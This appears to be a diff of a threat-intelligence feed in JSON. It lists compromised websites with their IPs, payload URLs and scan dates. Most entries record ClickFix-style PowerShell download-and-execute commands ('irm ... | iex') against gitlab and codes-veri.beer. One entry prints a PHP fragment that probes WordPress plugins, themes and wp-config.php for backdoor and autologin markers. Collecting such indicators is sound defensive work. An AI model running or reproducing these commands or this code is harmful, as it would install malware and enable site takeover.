@@ -1,5 +1,104 @@
 [
   {
+    "UrlDomain": "rotho.lt",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148",
+      "https://platform.twitter.com/jot.html"
+    ],
+    "IP": [
+      "194.135.87.42"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx53e179023h0oml0ookq0ug",
+    "ScannedAt": "2026-12-01T19:30:51.493000+00:00"
+  },
+  {
+    "UrlDomain": "secondtrend.pl",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "46.242.238.143"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx52uzy801zv0omlqp24qnn2",
+    "ScannedAt": "2026-12-01T19:16:03.392000+00:00"
+  },
+  {
+    "UrlDomain": "rcctalents.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "185.196.102.116"
+    ],
+    "Related": [],
+    "Payload": "ClickFix Win+R instruction: ...rV6Xj1mGflAdHLIxOPyCCRuvGb1TH1tZg79p2tKrnmBKJJ14ArRNGbLt/vu5rEJa7j0X6uxf9zuOV68kaMxTEOwvZTy5SjtY1JvPuNdqmHryyw9y6qHdyVKB2EjSnF5sjY/G+W+99hqteqKKjqM6IbwIN+RsqYNsvjmciBMfm9ySD2kaE74q9osV2N0Xpbzqcuwr32jpd3rPvCM73U+iik4jq1QInvbVKQyGjU+6LInGO0lp5np5/9eePkYOMEwMsgE5bOZsrg8ZuOaryngzOU7LVAoJciiEmFlygU1Jk8wvKzwNU...",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmx52tpxv01y30omldi23hkcx",
+    "ScannedAt": "2026-12-01T19:15:03.727000+00:00"
+  },
+  {
+    "UrlDomain": "breakerculture.com",
+    "DeliveryUrl": [
+      "likingdropout.site"
+    ],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "23.235.221.49"
+    ],
+    "Related": [],
+    "Payload": "$tok='38pfy4F1nQehhmMvjC51n60SBAfIqTGNIQFHbuXR1R8';$id='f4b06c7ed3e71649';$interval=420; function _ea_inv($cfg){ $r=array('ts'=>time(),'wp'=>(function_exists('get_bloginfo')?get_bloginfo('version'):''),'php'=>PHP_VERSION); $chk=function($p,$m){$o=array('path'=>$p,'exists'=>false,'marker'=>false,'size'=>0);if(!$p||!is_string($p))return $o; if(@is_file($p)){$b=@file_get_contents($p);$o['exists']=true;$o['size']=strlen((string)$b);$o['marker']=($b&&strpos($b,$m)!==false);}return $o;}; $r['stub']=$chk($cfg['stub'],$cfg['ctrl']); $vis=array('plugin'=>null,'paths'=>array()); foreach($cfg['vis_paths'] as $_vp){$vis['paths'][]=$chk($_vp,$cfg['vis']);} $found=null;foreach($vis['paths'] as $_p){if(!empty($_p['marker'])){$found=$_p;break;}} if(!$found){$pd=WP_CONTENT_DIR.'/plugins';if(@is_dir($pd)){foreach(@glob($pd.'/*/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_plug')!==false){$found=$chk($_f,'// ea_plug');break;}}} $vis['plugin']=$found?:array('path'=>'','exists'=>false,'marker'=>false); $r['visitor']=$vis; $mu=array('path'=>'','exists'=>false,'marker'=>false);$md=WP_CONTENT_DIR.'/mu-plugins'; if(@is_dir($md)){foreach(@glob($md.'/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_mu')!==false){$mu=$chk($_f,'// ea_mu');break;}}} $r['mu_autologin']=$mu; $ft=0;$fw=0;$td=WP_CONTENT_DIR.'/themes';if(@is_dir($td)){foreach(@glob($td.'/*/functions.php')?:array() as $_f){$ft++;$b=@file_get_contents($_f);if($b&&strpos($b,'// _ea_al')!==false)$fw++;}} $r['functions_autologin']=array('themes_total'=>$ft,'themes_with_marker'=>$fw); $wpc=array('path'=>(defined('ABSPATH')?ABSPATH.'wp-config.php':''),'exists'=>false,'marker'=>false); if($wpc['path']&&@is_file($wpc['path'])){$b=@file_get_contents($wpc['path']);$wpc['exists']=true;$wpc['marker']=($b&&(",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmx52qpr401x00oml6v709yna",
+    "ScannedAt": "2026-12-01T19:12:43.555000+00:00"
+  },
+  {
+    "UrlDomain": "baobab-assurances.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "185.135.132.107"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx52qc0901w20omluv45zmav",
+    "ScannedAt": "2026-12-01T19:12:25.754000+00:00"
+  },
+  {
     "UrlDomain": "steelcraft-nw.org",
     "DeliveryUrl": [
       "87o6euix.artoftheseas.com"
@@ -2210,113 +2309,5 @@
     ],
     "ReportId": "cmx297on408w10omlccpz372s",
     "ScannedAt": "2026-11-29T19:50:34.398000+00:00"
-  },
-  {
-    "UrlDomain": "hawksbillhomescarolina.com",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "188.114.97.0"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/bd59f763b48c1bfa",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=3a4cbee7efe202a2084b40f3ee3adb6fe03f042266d1dc97&amp;_v=29933013",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=3a4cbee7efe202a2084b40f3ee3adb6fe03f042266d1dc97&_v=29933013",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/bd59f763b48c1bfa'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/bd59f763b48c1bfa"
-    ],
-    "ReportId": "cmx28mh8q088x0oml91wfxffb",
-    "ScannedAt": "2026-11-29T19:34:05.051000+00:00"
-  },
-  {
-    "UrlDomain": "saltshakers.church",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "109.106.188.19"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/cc5be68dff06c367",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&amp;_v=29933008",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/cc5be68dff06c367'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/cc5be68dff06c367"
-    ],
-    "ReportId": "cmx28g4e107ze0oml4z0tkc7f",
-    "ScannedAt": "2026-11-29T19:29:08.486000+00:00"
-  },
-  {
-    "UrlDomain": "mercadofirm.com",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "172.67.137.5"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/316ff8fb219ed847",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=a3946e3ded820e3d2f02885bf63c8a3a176d58bb9403b402&amp;_v=29932992",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&amp;_v=29932992",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/316ff8fb219ed847'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/316ff8fb219ed847"
-    ],
-    "ReportId": "cmx27vljx074o0oml500vnxc0",
-    "ScannedAt": "2026-11-29T19:13:10.914000+00:00"
-  },
-  {
-    "UrlDomain": "www.mobile-werbelogistik.de",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "193.141.3.65"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/c8ef810659113e68",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/c8ef810659113e68'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/c8ef810659113e68"
-    ],
-    "ReportId": "cmx27jz5x06kr0oml1a5tfjza",
-    "ScannedAt": "2026-11-29T19:04:08.712000+00:00"
   }
 ]
